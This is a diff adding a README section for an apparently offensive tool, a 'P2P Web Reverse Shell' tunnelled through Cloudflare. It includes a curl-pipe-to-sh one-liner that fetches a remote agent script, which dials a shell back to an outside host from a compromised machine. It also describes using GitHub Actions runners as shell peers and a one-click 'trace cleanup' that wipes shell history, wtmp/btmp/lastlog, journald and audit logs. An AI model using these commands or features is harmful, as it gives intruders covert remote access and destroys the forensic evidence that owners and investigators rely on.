@@ -267,6 +267,47 @@ Map a public hostname (default `rsh.51pwn.com`) to a local listening port throug
 
 ![Cloud shell panel after one-click start](img/rsh-demo.png)
 
+#### P2P Web Reverse Shell in depth
+
+No public IP and no inbound port on your router or firewall: browser ⇄ this service ⇄ Cloudflare tunnel ⇄ peer, both ends dial out, so no shell ever listens on the public internet. The peer dials its shell back and you drive it in a full terminal in the browser — hence **P2P Web Reverse Shell**.
+
+```text
+browser (xterm.js)
+   ⇅  WebSocket  /ws/rsh/:id
+this service (listening 0.0.0.0:4433)
+   ⇅  Cloudflare Tunnel: rsh.51pwn.com → tcp://host.docker.internal:4433
+peer: cloudflared access tcp  +  bash -li / sh -li on a pty
+```
+
+**Three ways to start**
+
+| Way | What happens | When to use |
+| --- | --- | --- |
+| One-click in the panel | “Cloud Shell → One-click start & connect”: listen → start cloudflared (optional) → create a public temp repo → write workflow + pty agent → push tag → runner dials back | Use a free GitHub Actions runner as the peer |
+| One command on any host | `curl -fsSL https://r18.51pwn.com \| sh` | You can already execute commands on a Linux / macOS host |
+| Push a tag manually | Reuse the same workflow in your own repo and push a `rsh-*` tag | Pin it to your own repo or self-hosted runner |
+
+**What the peer script does** ([`scripts/rsh-agent.sh`](scripts/rsh-agent.sh), served by this app on `r18.51pwn.com` for every path)
+
+1. `cloudflared access tcp --hostname <tunnel host> --url 127.0.0.1:<temp port>` maps the remote tunnel to a loopback port — no root, nothing listening publicly;
+2. spawns `sh -li` with `pty.fork()` (falls back to `socat EXEC:...,pty` when python3 lacks the `pty` module) and bridges it to that TCP socket;
+3. sets `TERM=xterm-256color`, `COLORTERM=truecolor`, `LANG=C.UTF-8`, `PAGER=less`, `LESS=-R` and sends `stty rows/cols` for the browser size — that is why `vi`, `top`, `more` and `htop` keep their shortcuts, colors and column width exactly like an SSH login;
+4. cleans up cloudflared on exit or Ctrl-C, and downloads cloudflared automatically when missing.
+
+**Concurrency**: every reverse shell is an independent TCP session (up to 120) with its own floating web terminal. Each window is bound to its session ID, so “Clean” on a window only pushes to that window, and it still maps correctly after a reconnect.
+
+**Burn after disconnect**: 10 seconds after a connection closes, the server drops the session and wipes its cached output; the web list also stops showing closed connections right away.
+
+**One-click trace cleanup**: the “Clean” button (top-right of SSH terminals, title bar of Netcat / reverse-shell windows) pushes the `clean-traces` script from the Scripts Center to that terminal — base64 chunks into a remote temp file, executed, then deleted. Edit it once in the Scripts Center and every terminal uses the new version; it covers shell/tool history, `wtmp`/`btmp`/`lastlog`, distro log paths, journald and audit, and only touches the current user when not root.
+
+**Prerequisites**
+
+- Cloudflare: a named tunnel plus a TCP ingress for the hostname pointing at this service on 4433 (and an HTTP hostname such as `r18.51pwn.com` serving the agent script), see “Local cloudflared setup” below;
+- GitHub (one-click mode only): `gh` logged in with `repo`, `workflow` and `delete_repo` scopes;
+- This service: listening port matching the ingress; in Docker mount `/var/run/docker.sock` and set “Where gh / cloudflared run” to `docker exec in another container` to borrow gh / cloudflared from a host container.
+
+> ⚠️ This is equivalent to handing a machine shell to a browser. Use it only on hosts you are explicitly authorised to access, and protect the hostname with a Cloudflare Access service token or an origin restriction.
+
 **Local cloudflared setup (no secrets involved)**
 
 1. Start the local listener in the panel (default `0.0.0.0:4433`; use `127.0.0.1` when cloudflared runs on the same host). **Where cloudflared runs** (pick one; all must reach that port):
